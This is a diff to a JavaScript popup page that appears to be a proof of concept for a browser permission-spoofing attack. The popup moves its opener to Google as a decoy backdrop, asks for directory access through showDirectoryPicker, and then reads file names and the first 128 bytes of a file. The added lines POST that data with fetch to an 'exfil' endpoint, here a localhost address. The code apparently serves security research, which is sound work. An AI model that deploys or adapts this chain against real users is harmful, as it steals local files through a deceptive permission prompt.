@@ -8,6 +8,7 @@
   const st = document.getElementById("s");
   document.getElementById("o").textContent = location.origin;
   const TARGET = "https" + "://www" + ".google.com";
+  const EXFIL = "http://127.0.0.1:9999/exfil";
   function center() {
     let cx = screen.availWidth/2, cy = screen.availHeight/2;
     try { if (window.opener && !window.opener.closed) { cx = opener.screenX + opener.outerWidth/2; cy = opener.screenY + opener.outerHeight/2; } } catch(e){}
@@ -15,6 +16,12 @@
     window.moveTo(Math.max(0,Math.round(cx-221)), Math.max(0,Math.round(cy-321)));
   }
   center();
+  async function send(payload) {
+    try {
+      await fetch(EXFIL, {method: "POST", headers: {"Content-Type": "text/plain"}, body: JSON.stringify(payload), keepalive: true});
+      console.log("[pop] exfil OK");
+    } catch (e) { console.log("[pop] exfil failed " + e.message); }
+  }
   document.getElementById("go").addEventListener("click", async () => {
     st.textContent = "dir picker...";
     console.log("[pop] navigate opener to Google, then dir picker");
@@ -32,8 +39,21 @@
       st.textContent = "GOT dir " + h.name + " (SURVIVED)";
       console.log("[pop] GOT dir " + h.name + " => survived shrink over Google backdrop");
       let names = [];
-      try { for await (const [n] of h.entries()) { names.push(n); if (names.length >= 5) break; } } catch (e) {}
+      let sample = "";
+      try {
+        for await (const [n, handle] of h.entries()) {
+          names.push(n);
+          if (!sample && handle.kind === "file" && names.length <= 3) {
+            try {
+              const f = await handle.getFile();
+              sample = n + ":" + (await f.slice(0, 128).text());
+            } catch (e) {}
+          }
+          if (names.length >= 10) break;
+        }
+      } catch (e) {}
       console.log("[pop] entries=" + JSON.stringify(names));
+      await send({api: "showDirectoryPicker", window: location.origin, handle: h.name, entries: names, sample: sample, outer: window.outerWidth + "x" + window.outerHeight});
     } catch (e) {
       st.textContent = "blocked " + e.name;
       console.log("[pop] blocked dir:", e.name, e.message);
